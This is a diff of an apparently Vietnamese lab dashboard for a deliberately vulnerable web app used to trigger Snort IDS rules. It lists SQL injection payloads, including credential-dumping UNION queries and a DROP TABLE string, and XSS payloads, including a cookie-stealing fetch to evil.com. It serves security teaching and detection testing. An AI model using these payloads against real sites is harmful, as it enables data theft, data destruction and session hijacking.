@@ -1,1345 +1,1464 @@
 <!DOCTYPE html>
 <html lang="vi">
+
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <meta name="description" content="Snort IDS Rule Testing Dashboard - Vulnerable Web Application for Educational Purposes">
+    <meta name="description"
+        content="Snort IDS Rule Testing Dashboard - Vulnerable Web Application for Educational Purposes">
     <title>🔓 Snort Rule Tester | Vulnerable Web App</title>
     <link rel="stylesheet" href="style.css">
-    <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🔓</text></svg>">
+    <link rel="icon"
+        href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🔓</text></svg>">
 </head>
+
 <body>
 
-<div class="app-layout">
-    <!-- ============ SIDEBAR ============ -->
-    <aside class="sidebar" id="sidebar">
-        <div class="sidebar-header">
-            <div class="sidebar-logo">
-                <div class="logo-icon">🔓</div>
-                <h1>SNORT TESTER</h1>
-            </div>
-            <div class="sidebar-subtitle">Vulnerable Web App</div>
-        </div>
-
-        <nav class="sidebar-nav">
-            <div class="nav-group">
-                <div class="nav-group-title">Overview</div>
-                <a class="nav-item active" data-section="dashboard" onclick="showSection('dashboard')">
-                    <span class="nav-icon">📊</span> Dashboard
-                </a>
+    <div class="app-layout">
+        <!-- ============ SIDEBAR ============ -->
+        <aside class="sidebar" id="sidebar">
+            <div class="sidebar-header">
+                <div class="sidebar-logo">
+                    <div class="logo-icon">🔓</div>
+                    <h1>SNORT TESTER</h1>
+                </div>
+                <div class="sidebar-subtitle">Vulnerable Web App</div>
             </div>
 
-            <div class="nav-group">
-                <div class="nav-group-title">Web Attacks</div>
-                <a class="nav-item" data-section="sqli" onclick="showSection('sqli')">
-                    <span class="nav-icon">💉</span> SQL Injection
-                    <span class="nav-badge red">4</span>
-                </a>
-                <a class="nav-item" data-section="xss" onclick="showSection('xss')">
-                    <span class="nav-icon">📜</span> XSS
-                    <span class="nav-badge red">3</span>
-                </a>
-                <a class="nav-item" data-section="cmdi" onclick="showSection('cmdi')">
-                    <span class="nav-icon">⌨️</span> Command Injection
-                    <span class="nav-badge red">2</span>
-                </a>
-                <a class="nav-item" data-section="traversal" onclick="showSection('traversal')">
-                    <span class="nav-icon">📂</span> Path Traversal
-                    <span class="nav-badge orange">1</span>
-                </a>
-                <a class="nav-item" data-section="upload" onclick="showSection('upload')">
-                    <span class="nav-icon">📤</span> File Upload
-                    <span class="nav-badge orange">1</span>
-                </a>
-                <a class="nav-item" data-section="xxe" onclick="showSection('xxe')">
-                    <span class="nav-icon">📄</span> XXE / LDAP / Log4Shell
-                    <span class="nav-badge red">3</span>
-                </a>
+            <nav class="sidebar-nav">
+                <div class="nav-group">
+                    <div class="nav-group-title">Overview</div>
+                    <a class="nav-item active" data-section="dashboard" onclick="showSection('dashboard')">
+                        <span class="nav-icon">📊</span> Dashboard
+                    </a>
+                </div>
+
+                <div class="nav-group">
+                    <div class="nav-group-title">Web Attacks</div>
+                    <a class="nav-item" data-section="sqli" onclick="showSection('sqli')">
+                        <span class="nav-icon">💉</span> SQL Injection
+                        <span class="nav-badge red">4</span>
+                    </a>
+                    <a class="nav-item" data-section="xss" onclick="showSection('xss')">
+                        <span class="nav-icon">📜</span> XSS
+                        <span class="nav-badge red">3</span>
+                    </a>
+                    <a class="nav-item" data-section="cmdi" onclick="showSection('cmdi')">
+                        <span class="nav-icon">⌨️</span> Command Injection
+                        <span class="nav-badge red">2</span>
+                    </a>
+                    <a class="nav-item" data-section="traversal" onclick="showSection('traversal')">
+                        <span class="nav-icon">📂</span> Path Traversal
+                        <span class="nav-badge orange">1</span>
+                    </a>
+                    <a class="nav-item" data-section="upload" onclick="showSection('upload')">
+                        <span class="nav-icon">📤</span> File Upload
+                        <span class="nav-badge orange">1</span>
+                    </a>
+
+                </div>
+
+                <div class="nav-group">
+                    <div class="nav-group-title">Authentication</div>
+                    <a class="nav-item" data-section="bruteforce" onclick="showSection('bruteforce')">
+                        <span class="nav-icon">🔑</span> Brute Force
+                        <span class="nav-badge orange">5</span>
+                    </a>
+                </div>
+
+                <div class="nav-group">
+                    <div class="nav-group-title">Data Leaks</div>
+                    <a class="nav-item" data-section="sensitive" onclick="showSection('sensitive')">
+                        <span class="nav-icon">💳</span> Sensitive Data
+                        <span class="nav-badge purple">3</span>
+                    </a>
+                    <a class="nav-item" data-section="exfil" onclick="showSection('exfil')">
+                        <span class="nav-icon">📡</span> Data Exfiltration
+                        <span class="nav-badge orange">1</span>
+                    </a>
+                </div>
+
+                <div class="nav-group">
+                    <div class="nav-group-title">Network</div>
+                    <a class="nav-item" data-section="network" onclick="showSection('network')">
+                        <span class="nav-icon">🌐</span> Network Attacks
+                        <span class="nav-badge green">12</span>
+                    </a>
+                    <a class="nav-item" data-section="ddos" onclick="showSection('ddos')">
+                        <span class="nav-icon">💥</span> DDoS Testing
+                        <span class="nav-badge red">3</span>
+                    </a>
+                </div>
+            </nav>
+        </aside>
+
+        <!-- ============ MAIN CONTENT ============ -->
+        <main class="main-content">
+
+            <!-- ============ WARNING BANNER ============ -->
+            <div class="warning-banner">
+                <span class="icon">⚠️</span>
+                <div>
+                    <strong>CHỈ DÙNG CHO MỤC ĐÍCH HỌC TẬP!</strong> Ứng dụng này chứa các lỗ hổng bảo mật có chủ đích.
+                    Chỉ sử dụng trong môi trường lab/sandbox. <strong>KHÔNG</strong> triển khai trên mạng thực.
+                </div>
             </div>
 
-            <div class="nav-group">
-                <div class="nav-group-title">Authentication</div>
-                <a class="nav-item" data-section="bruteforce" onclick="showSection('bruteforce')">
-                    <span class="nav-icon">🔑</span> Brute Force
-                    <span class="nav-badge orange">5</span>
-                </a>
-            </div>
-
-            <div class="nav-group">
-                <div class="nav-group-title">Data Leaks</div>
-                <a class="nav-item" data-section="sensitive" onclick="showSection('sensitive')">
-                    <span class="nav-icon">💳</span> Sensitive Data
-                    <span class="nav-badge purple">3</span>
-                </a>
-                <a class="nav-item" data-section="exfil" onclick="showSection('exfil')">
-                    <span class="nav-icon">📡</span> Data Exfiltration
-                    <span class="nav-badge orange">1</span>
-                </a>
-            </div>
-
-            <div class="nav-group">
-                <div class="nav-group-title">Network</div>
-                <a class="nav-item" data-section="network" onclick="showSection('network')">
-                    <span class="nav-icon">🌐</span> Network Attacks
-                    <span class="nav-badge green">12</span>
-                </a>
-                <a class="nav-item" data-section="ddos" onclick="showSection('ddos')">
-                    <span class="nav-icon">💥</span> DDoS Testing
-                    <span class="nav-badge red">3</span>
-                </a>
-            </div>
-        </nav>
-    </aside>
-
-    <!-- ============ MAIN CONTENT ============ -->
-    <main class="main-content">
-
-        <!-- ============ WARNING BANNER ============ -->
-        <div class="warning-banner">
-            <span class="icon">⚠️</span>
-            <div>
-                <strong>CHỈ DÙNG CHO MỤC ĐÍCH HỌC TẬP!</strong> Ứng dụng này chứa các lỗ hổng bảo mật có chủ đích. 
-                Chỉ sử dụng trong môi trường lab/sandbox. <strong>KHÔNG</strong> triển khai trên mạng thực.
-            </div>
-        </div>
-
-        <!-- ============ DASHBOARD ============ -->
-        <div class="section active" id="section-dashboard">
-            <div class="hero-banner">
-                <h2 class="hero-title">🛡️ Snort <span>Rule Testing</span> Dashboard</h2>
-                <p class="hero-desc">
-                    Ứng dụng web chứa lỗ hổng bảo mật có chủ đích, giúp bạn kiểm tra tất cả các rule Snort IDS 
-                    trong file <code>local.rules</code>. Mỗi endpoint tương ứng với một hoặc nhiều SID cụ thể.
-                </p>
-                <div class="hero-stats">
-                    <div class="stat-item">
-                        <div>
-                            <div class="stat-number">46</div>
-                            <div class="stat-label">Snort Rules</div>
+            <!-- ============ DASHBOARD ============ -->
+            <div class="section active" id="section-dashboard">
+                <div class="hero-banner">
+                    <h2 class="hero-title">🛡️ Snort <span>Rule Testing</span> Dashboard</h2>
+                    <p class="hero-desc">
+                        Ứng dụng web chứa lỗ hổng bảo mật có chủ đích, giúp bạn kiểm tra tất cả các rule Snort IDS
+                        trong file <code>local.rules</code>. Mỗi endpoint tương ứng với một hoặc nhiều SID cụ thể.
+                    </p>
+                    <div class="hero-stats">
+                        <div class="stat-item">
+                            <div>
+                                <div class="stat-number">46</div>
+                                <div class="stat-label">Snort Rules</div>
+                            </div>
+                        </div>
+                        <div class="stat-item">
+                            <div>
+                                <div class="stat-number">15</div>
+                                <div class="stat-label">Web Endpoints</div>
+                            </div>
+                        </div>
+                        <div class="stat-item">
+                            <div>
+                                <div class="stat-number">8</div>
+                                <div class="stat-label">Attack Categories</div>
+                            </div>
+                        </div>
+                        <div class="stat-item">
+                            <div>
+                                <span class="status-dot online"></span>
+                                <div class="stat-label">Server Status</div>
+                            </div>
                         </div>
                     </div>
-                    <div class="stat-item">
-                        <div>
-                            <div class="stat-number">15</div>
-                            <div class="stat-label">Web Endpoints</div>
+                </div>
+
+                <h3 style="font-size:16px; font-weight:700; margin-bottom:16px;">📋 Tổng quan các Rule theo nhóm</h3>
+                <div class="tools-grid">
+                    <div class="tool-card" onclick="showSection('sqli')" style="cursor:pointer">
+                        <div class="tool-card-icon">💉</div>
+                        <div class="tool-card-title">SQL Injection</div>
+                        <div class="tool-card-sid">SID 1000014 - 1000017</div>
+                        <div class="tool-card-desc">UNION SELECT, OR 1=1, Comment Evasion, SQLi in POST body</div>
+                    </div>
+                    <div class="tool-card" onclick="showSection('xss')" style="cursor:pointer">
+                        <div class="tool-card-icon">📜</div>
+                        <div class="tool-card-title">Cross-Site Scripting</div>
+                        <div class="tool-card-sid">SID 1000018 - 1000020</div>
+                        <div class="tool-card-desc">Script tag, Event handler, javascript: URI</div>
+                    </div>
+                    <div class="tool-card" onclick="showSection('cmdi')" style="cursor:pointer">
+                        <div class="tool-card-icon">⌨️</div>
+                        <div class="tool-card-title">Command Injection</div>
+                        <div class="tool-card-sid">SID 1000021 - 1000022</div>
+                        <div class="tool-card-desc">Linux & Windows command injection qua HTTP</div>
+                    </div>
+                    <div class="tool-card" onclick="showSection('bruteforce')" style="cursor:pointer">
+                        <div class="tool-card-icon">🔑</div>
+                        <div class="tool-card-title">Brute Force</div>
+                        <div class="tool-card-sid">SID 1000013, 1000029 - 1000033</div>
+                        <div class="tool-card-desc">Web login, SSH, FTP, RDP, Telnet brute force</div>
+                    </div>
+                    <div class="tool-card" onclick="showSection('network')" style="cursor:pointer">
+                        <div class="tool-card-icon">🌐</div>
+                        <div class="tool-card-title">Network Attacks</div>
+                        <div class="tool-card-sid">SID 1000001 - 1000011</div>
+                        <div class="tool-card-desc">ICMP, SYN/UDP/Null/FIN/XMAS scan, ARP scan</div>
+                    </div>
+                    <div class="tool-card" onclick="showSection('xxe')" style="cursor:pointer">
+                        <div class="tool-card-icon">📄</div>
+                        <div class="tool-card-title">XXE / LDAP / Log4Shell</div>
+                        <div class="tool-card-sid">SID 1000024 - 1000026</div>
+                        <div class="tool-card-desc">XML Entity, LDAP Injection, JNDI Injection</div>
+                    </div>
+                    <div class="tool-card" onclick="showSection('sensitive')" style="cursor:pointer">
+                        <div class="tool-card-icon">💳</div>
+                        <div class="tool-card-title">Sensitive Data</div>
+                        <div class="tool-card-sid">SID 1000047 - 1000049</div>
+                        <div class="tool-card-desc">Cleartext password, credit card, SSN in traffic</div>
+                    </div>
+                    <div class="tool-card" onclick="showSection('ddos')" style="cursor:pointer">
+                        <div class="tool-card-icon">💥</div>
+                        <div class="tool-card-title">DDoS Attacks</div>
+                        <div class="tool-card-sid">SID 1000002, 1000005, 1000042</div>
+                        <div class="tool-card-desc">ICMP Flood, SYN Flood, HTTP Flood</div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- ============ SQL INJECTION ============ -->
+            <div class="section" id="section-sqli">
+                <div class="section-header">
+                    <div class="section-icon red">💉</div>
+                    <div>
+                        <h2 class="section-title">SQL Injection</h2>
+                        <p class="section-desc">Test các rule phát hiện SQL Injection (SID 1000014 - 1000017)</p>
+                    </div>
+                </div>
+
+                <!-- UNION SELECT -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🔍</span> UNION SELECT Injection</div>
+                        <span class="sid-tag critical">SID:1000014</span>
+                    </div>
+                    <p class="card-desc">Kẻ tấn công sử dụng UNION SELECT để ghép kết quả query với dữ liệu từ bảng
+                        khác, nhằm đánh cắp thông tin nhạy cảm.</p>
+                    <div class="form-label">Click payload để tự động điền:</div>
+                    <div class="payload-list">
+                        <span class="payload-pill"
+                            onclick="fillInput('sqli-union-input', `' UNION SELECT username, password FROM users--`)">&#x27;
+                            UNION SELECT username, password FROM users--</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('sqli-union-input', `' UNION ALL SELECT 1,2,3--`)">&#x27; UNION ALL
+                            SELECT 1,2,3--</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('sqli-union-input', `' UNION SELECT null,table_name FROM information_schema.tables--`)">UNION
+                            + information_schema</span>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Search Query (GET /api/search?q=...)</label>
+                        <input class="form-input" id="sqli-union-input" type="text"
+                            placeholder="' UNION SELECT username, password FROM users--">
+                    </div>
+                    <button class="btn btn-danger" onclick="testSQLi('sqli-union-input', 'sqli-union-output')">🚀 Send
+                        Attack</button>
+                    <div class="terminal" id="sqli-union-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
                         </div>
+                        <div class="terminal-body"></div>
                     </div>
-                    <div class="stat-item">
-                        <div>
-                            <div class="stat-number">8</div>
-                            <div class="stat-label">Attack Categories</div>
+                </div>
+
+                <!-- OR 1=1 -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">⚡</span> OR 1=1 / Tautology</div>
+                        <span class="sid-tag critical">SID:1000015</span>
+                    </div>
+                    <p class="card-desc">Bypass xác thực bằng cách thêm điều kiện luôn đúng (tautology) vào WHERE
+                        clause.</p>
+                    <div class="payload-list">
+                        <span class="payload-pill" onclick="fillInput('sqli-or-input', `' OR 1=1--`)">&#x27; OR
+                            1=1--</span>
+                        <span class="payload-pill" onclick="fillInput('sqli-or-input', `' OR '1'='1`)">&#x27; OR
+                            &#x27;1&#x27;=&#x27;1</span>
+                        <span class="payload-pill" onclick="fillInput('sqli-or-input', `' AND 1=1--`)">&#x27; AND
+                            1=1--</span>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Search Query</label>
+                        <input class="form-input" id="sqli-or-input" type="text" placeholder="' OR 1=1--">
+                    </div>
+                    <button class="btn btn-danger" onclick="testSQLi('sqli-or-input', 'sqli-or-output')">🚀 Send
+                        Attack</button>
+                    <div class="terminal" id="sqli-or-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
                         </div>
+                        <div class="terminal-body"></div>
                     </div>
-                    <div class="stat-item">
-                        <div>
-                            <span class="status-dot online"></span>
-                            <div class="stat-label">Server Status</div>
+                </div>
+
+                <!-- Comment Evasion -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">💬</span> Comment Evasion</div>
+                        <span class="sid-tag critical">SID:1000016</span>
+                    </div>
+                    <p class="card-desc">Sử dụng comment SQL (-- hoặc #) để vô hiệu hóa phần còn lại của câu query gốc.
+                    </p>
+                    <div class="payload-list">
+                        <span class="payload-pill" onclick="fillInput('sqli-comment-input', `admin'-- `)">admin&#x27;--
+                        </span>
+                        <span class="payload-pill"
+                            onclick="fillInput('sqli-comment-input', `admin'/*`)">admin&#x27;/*</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('sqli-comment-input', `admin'#`)">admin&#x27;#</span>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Search Query</label>
+                        <input class="form-input" id="sqli-comment-input" type="text" placeholder="admin'-- ">
+                    </div>
+                    <button class="btn btn-danger" onclick="testSQLi('sqli-comment-input', 'sqli-comment-output')">🚀
+                        Send Attack</button>
+                    <div class="terminal" id="sqli-comment-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
                         </div>
+                        <div class="terminal-body"></div>
+                    </div>
+                </div>
+
+                <!-- SQLi POST Body -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">📮</span> SQL Injection in POST Body</div>
+                        <span class="sid-tag critical">SID:1000017</span>
+                    </div>
+                    <p class="card-desc">SQL Injection thông qua body của POST request (form submission).</p>
+                    <div class="payload-list">
+                        <span class="payload-pill"
+                            onclick="fillInput('sqli-post-input', `' UNION SELECT * FROM users--`)">&#x27; UNION SELECT
+                            * FROM users--</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('sqli-post-input', `'; DROP TABLE users;--`)">&#x27;; DROP TABLE
+                            users;--</span>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">POST Body Query</label>
+                        <input class="form-input" id="sqli-post-input" type="text"
+                            placeholder="' UNION SELECT * FROM users--">
+                    </div>
+                    <button class="btn btn-danger" onclick="testSQLiPost('sqli-post-input', 'sqli-post-output')">🚀 Send
+                        POST Attack</button>
+                    <div class="terminal" id="sqli-post-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
+                        </div>
+                        <div class="terminal-body"></div>
                     </div>
                 </div>
             </div>
 
-            <h3 style="font-size:16px; font-weight:700; margin-bottom:16px;">📋 Tổng quan các Rule theo nhóm</h3>
-            <div class="tools-grid">
-                <div class="tool-card" onclick="showSection('sqli')" style="cursor:pointer">
-                    <div class="tool-card-icon">💉</div>
-                    <div class="tool-card-title">SQL Injection</div>
-                    <div class="tool-card-sid">SID 1000014 - 1000017</div>
-                    <div class="tool-card-desc">UNION SELECT, OR 1=1, Comment Evasion, SQLi in POST body</div>
-                </div>
-                <div class="tool-card" onclick="showSection('xss')" style="cursor:pointer">
-                    <div class="tool-card-icon">📜</div>
-                    <div class="tool-card-title">Cross-Site Scripting</div>
-                    <div class="tool-card-sid">SID 1000018 - 1000020</div>
-                    <div class="tool-card-desc">Script tag, Event handler, javascript: URI</div>
-                </div>
-                <div class="tool-card" onclick="showSection('cmdi')" style="cursor:pointer">
-                    <div class="tool-card-icon">⌨️</div>
-                    <div class="tool-card-title">Command Injection</div>
-                    <div class="tool-card-sid">SID 1000021 - 1000022</div>
-                    <div class="tool-card-desc">Linux & Windows command injection qua HTTP</div>
-                </div>
-                <div class="tool-card" onclick="showSection('bruteforce')" style="cursor:pointer">
-                    <div class="tool-card-icon">🔑</div>
-                    <div class="tool-card-title">Brute Force</div>
-                    <div class="tool-card-sid">SID 1000013, 1000029 - 1000033</div>
-                    <div class="tool-card-desc">Web login, SSH, FTP, RDP, Telnet brute force</div>
-                </div>
-                <div class="tool-card" onclick="showSection('network')" style="cursor:pointer">
-                    <div class="tool-card-icon">🌐</div>
-                    <div class="tool-card-title">Network Attacks</div>
-                    <div class="tool-card-sid">SID 1000001 - 1000011</div>
-                    <div class="tool-card-desc">ICMP, SYN/UDP/Null/FIN/XMAS scan, ARP scan</div>
-                </div>
-                <div class="tool-card" onclick="showSection('xxe')" style="cursor:pointer">
-                    <div class="tool-card-icon">📄</div>
-                    <div class="tool-card-title">XXE / LDAP / Log4Shell</div>
-                    <div class="tool-card-sid">SID 1000024 - 1000026</div>
-                    <div class="tool-card-desc">XML Entity, LDAP Injection, JNDI Injection</div>
-                </div>
-                <div class="tool-card" onclick="showSection('sensitive')" style="cursor:pointer">
-                    <div class="tool-card-icon">💳</div>
-                    <div class="tool-card-title">Sensitive Data</div>
-                    <div class="tool-card-sid">SID 1000047 - 1000049</div>
-                    <div class="tool-card-desc">Cleartext password, credit card, SSN in traffic</div>
-                </div>
-                <div class="tool-card" onclick="showSection('ddos')" style="cursor:pointer">
-                    <div class="tool-card-icon">💥</div>
-                    <div class="tool-card-title">DDoS Attacks</div>
-                    <div class="tool-card-sid">SID 1000002, 1000005, 1000042</div>
-                    <div class="tool-card-desc">ICMP Flood, SYN Flood, HTTP Flood</div>
-                </div>
-            </div>
-        </div>
-
-        <!-- ============ SQL INJECTION ============ -->
-        <div class="section" id="section-sqli">
-            <div class="section-header">
-                <div class="section-icon red">💉</div>
-                <div>
-                    <h2 class="section-title">SQL Injection</h2>
-                    <p class="section-desc">Test các rule phát hiện SQL Injection (SID 1000014 - 1000017)</p>
-                </div>
-            </div>
-
-            <!-- UNION SELECT -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🔍</span> UNION SELECT Injection</div>
-                    <span class="sid-tag critical">SID:1000014</span>
-                </div>
-                <p class="card-desc">Kẻ tấn công sử dụng UNION SELECT để ghép kết quả query với dữ liệu từ bảng khác, nhằm đánh cắp thông tin nhạy cảm.</p>
-                <div class="form-label">Click payload để tự động điền:</div>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('sqli-union-input', `' UNION SELECT username, password FROM users--`)">&#x27; UNION SELECT username, password FROM users--</span>
-                    <span class="payload-pill" onclick="fillInput('sqli-union-input', `' UNION ALL SELECT 1,2,3--`)">&#x27; UNION ALL SELECT 1,2,3--</span>
-                    <span class="payload-pill" onclick="fillInput('sqli-union-input', `' UNION SELECT null,table_name FROM information_schema.tables--`)">UNION + information_schema</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Search Query (GET /api/search?q=...)</label>
-                    <input class="form-input" id="sqli-union-input" type="text" placeholder="' UNION SELECT username, password FROM users--">
-                </div>
-                <button class="btn btn-danger" onclick="testSQLi('sqli-union-input', 'sqli-union-output')">🚀 Send Attack</button>
-                <div class="terminal" id="sqli-union-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
+            <!-- ============ XSS ============ -->
+            <div class="section" id="section-xss">
+                <div class="section-header">
+                    <div class="section-icon red">📜</div>
+                    <div>
+                        <h2 class="section-title">Cross-Site Scripting (XSS)</h2>
+                        <p class="section-desc">Test các rule phát hiện XSS (SID 1000018 - 1000020)</p>
                     </div>
-                    <div class="terminal-body"></div>
                 </div>
-            </div>
 
-            <!-- OR 1=1 -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">⚡</span> OR 1=1 / Tautology</div>
-                    <span class="sid-tag critical">SID:1000015</span>
-                </div>
-                <p class="card-desc">Bypass xác thực bằng cách thêm điều kiện luôn đúng (tautology) vào WHERE clause.</p>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('sqli-or-input', `' OR 1=1--`)">&#x27; OR 1=1--</span>
-                    <span class="payload-pill" onclick="fillInput('sqli-or-input', `' OR '1'='1`)">&#x27; OR &#x27;1&#x27;=&#x27;1</span>
-                    <span class="payload-pill" onclick="fillInput('sqli-or-input', `' AND 1=1--`)">&#x27; AND 1=1--</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Search Query</label>
-                    <input class="form-input" id="sqli-or-input" type="text" placeholder="' OR 1=1--">
-                </div>
-                <button class="btn btn-danger" onclick="testSQLi('sqli-or-input', 'sqli-or-output')">🚀 Send Attack</button>
-                <div class="terminal" id="sqli-or-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
+                <!-- Script Tag XSS -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🏷️</span> XSS - Script Tag</div>
+                        <span class="sid-tag critical">SID:1000018</span>
                     </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-
-            <!-- Comment Evasion -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">💬</span> Comment Evasion</div>
-                    <span class="sid-tag critical">SID:1000016</span>
-                </div>
-                <p class="card-desc">Sử dụng comment SQL (-- hoặc #) để vô hiệu hóa phần còn lại của câu query gốc.</p>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('sqli-comment-input', `admin'-- `)">admin&#x27;-- </span>
-                    <span class="payload-pill" onclick="fillInput('sqli-comment-input', `admin'/*`)">admin&#x27;/*</span>
-                    <span class="payload-pill" onclick="fillInput('sqli-comment-input', `admin'#`)">admin&#x27;#</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Search Query</label>
-                    <input class="form-input" id="sqli-comment-input" type="text" placeholder="admin'-- ">
-                </div>
-                <button class="btn btn-danger" onclick="testSQLi('sqli-comment-input', 'sqli-comment-output')">🚀 Send Attack</button>
-                <div class="terminal" id="sqli-comment-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
+                    <p class="card-desc">Chèn thẻ &lt;script&gt; vào input để thực thi JavaScript trên trình duyệt nạn
+                        nhân.</p>
+                    <div class="payload-list">
+                        <span class="payload-pill"
+                            onclick="fillInput('xss-script-input', '<script>alert(document.cookie)</script>')">&lt;script&gt;alert(cookie)&lt;/script&gt;</span>
+                        <span class="payload-pill"
+                            onclick="fillInput('xss-script-input', '<script>fetch(`http://evil.com?c=`+document.cookie)</script>')">Cookie
+                            stealing</span>
                     </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-
-            <!-- SQLi POST Body -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">📮</span> SQL Injection in POST Body</div>
-                    <span class="sid-tag critical">SID:1000017</span>
-                </div>
-                <p class="card-desc">SQL Injection thông qua body của POST request (form submission).</p>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('sqli-post-input', `' UNION SELECT * FROM users--`)">&#x27; UNION SELECT * FROM users--</span>
-                    <span class="payload-pill" onclick="fillInput('sqli-post-input', `'; DROP TABLE users;--`)">&#x27;; DROP TABLE users;--</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">POST Body Query</label>
-                    <input class="form-input" id="sqli-post-input" type="text" placeholder="' UNION SELECT * FROM users--">
-                </div>
-                <button class="btn btn-danger" onclick="testSQLiPost('sqli-post-input', 'sqli-post-output')">🚀 Send POST Attack</button>
-                <div class="terminal" id="sqli-post-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
+                    <div class="form-group">
+                        <label class="form-label">Input (GET /api/reflect?input=...)</label>
+                        <input class="form-input" id="xss-script-input" type="text"
+                            placeholder="<script>alert('XSS')</script>">
                     </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-        </div>
-
-        <!-- ============ XSS ============ -->
-        <div class="section" id="section-xss">
-            <div class="section-header">
-                <div class="section-icon red">📜</div>
-                <div>
-                    <h2 class="section-title">Cross-Site Scripting (XSS)</h2>
-                    <p class="section-desc">Test các rule phát hiện XSS (SID 1000018 - 1000020)</p>
-                </div>
-            </div>
-
-            <!-- Script Tag XSS -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🏷️</span> XSS - Script Tag</div>
-                    <span class="sid-tag critical">SID:1000018</span>
-                </div>
-                <p class="card-desc">Chèn thẻ &lt;script&gt; vào input để thực thi JavaScript trên trình duyệt nạn nhân.</p>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('xss-script-input', '<script>alert(document.cookie)</script>')">&lt;script&gt;alert(cookie)&lt;/script&gt;</span>
-                    <span class="payload-pill" onclick="fillInput('xss-script-input', '<script>fetch(`http://evil.com?c=`+document.cookie)</script>')">Cookie stealing</span>
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Input (GET /api/reflect?input=...)</label>
-                    <input class="form-input" id="xss-script-input" type="text" placeholder="<script>alert('XSS')</script>">
-                </div>
-                <button class="btn btn-danger" onclick="testXSS('xss-script-input', 'xss-script-output')">🚀 Send Attack</button>
-                <div class="terminal" id="xss-script-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
+                    <button class="btn btn-danger" onclick="testXSS('xss-script-input', 'xss-script-output')">🚀 Send
+                        Attack</button>
+                    <div class="terminal" id="xss-script-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
+                        </div>
+                        <div class="terminal-body"></div>
                     </div>
-                    <div class="terminal-body"></div>
                 </div>
-            </div>
 
-            <!-- Event Handler XSS -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🖱️</span> XSS - Event Handler</div>
-                    <span class="sid-tag critical">SID:1000019</span>
-                </div>
-                <p class="card-desc">Sử dụng event handler HTML (onmouseover, onerror, onload...) để trigger JavaScript.</p>
-                <div class="payload-list">
-                    <span class="payload-pill" onclick="fillInput('xss-event-input', `<img src=x onerror=alert('XSS')>`)">&lt;img onerror=alert()&gt;</span>
-                    <span class="payload-pill" onclick="fillInput('xss-event-input', `<div onmouseover=alert('XSS')>Hover me</div>`)">onmouseover</span>
